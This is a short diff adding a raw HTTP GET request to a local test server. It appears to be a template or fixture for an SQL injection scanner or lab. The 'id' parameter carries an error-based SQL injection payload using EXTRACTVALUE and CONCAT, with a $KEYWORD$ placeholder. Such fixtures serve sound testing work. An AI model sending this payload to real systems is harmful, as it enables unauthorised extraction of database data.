@@ -1,0 +1,4 @@
+GET /filtered_error_based?id=1%20AND%20EXTRACTVALUE(1,CONCAT(0x7e,'$KEYWORD$',0x7e))-- HTTP/1.1
+Host: 127.0.0.1:5000
+User-Agent: Mozilla/5.0
+Accept: */*
